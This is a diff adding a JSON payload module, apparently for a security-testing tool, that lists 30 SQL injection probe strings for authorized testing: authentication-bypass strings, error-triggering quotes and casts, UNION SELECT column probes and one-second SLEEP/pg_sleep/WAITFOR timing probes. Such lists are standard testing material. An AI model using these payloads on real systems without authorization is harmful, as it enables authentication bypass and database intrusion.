@@ -1,0 +1,23 @@
+{
+  "schema": "t4x-module-v1",
+  "id": "owasp-sqli",
+  "type": "payload",
+  "name": "SQL Injection Review Starters",
+  "version": "1.0.0",
+  "author": "Tausif Zaman",
+  "description": "30 auth-bypass, syntax/error, UNION and one-second timing probes for authorized fixtures. Adapt quoting and database dialect; these strings never run automatically.",
+  "icon_svg": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"#D6B56D\" stroke-width=\"1.5\" stroke-linecap=\"round\"><rect x=\"3\" y=\"3\" width=\"18\" height=\"18\" rx=\"3\"/><path d=\"M7 8l4 4-4 4M13 16h4\"/></svg>",
+  "category": "SQLi / auth, error, UNION, timing",
+  "payloads": [
+    "' OR '1'='1' -- ", "' OR 1=1 -- ", "\" OR \"1\"=\"1\" -- ", "admin' -- ",
+    "admin' #", "') OR ('1'='1' -- ", "' OR 'a'='a' /*", "1 OR 1=1", "1) OR (1=1) -- ",
+    "'", "\"", "')", "'))", "' AND '1'='2' -- ", "1 AND 1=2",
+    "' ORDER BY 1 -- ", "' ORDER BY 2 -- ", "' ORDER BY 3 -- ",
+    "' UNION SELECT NULL -- ", "' UNION SELECT NULL,NULL -- ", "' UNION SELECT NULL,NULL,NULL -- ",
+    "' UNION ALL SELECT NULL,NULL -- ", "' UNION SELECT 't4x-probe',NULL -- ",
+    "' AND CAST('t4x-probe' AS INT)=1 -- ", "' AND 1=CONVERT(INT,'t4x-probe') -- ",
+    "' AND SLEEP(1) -- ", "1 AND IF(1=1,SLEEP(1),0)",
+    "'; SELECT pg_sleep(1) -- ", "'; WAITFOR DELAY '0:0:1' -- ",
+    "' OR CASE WHEN 1=1 THEN pg_sleep(1) IS NULL ELSE FALSE END -- "
+  ]
+}
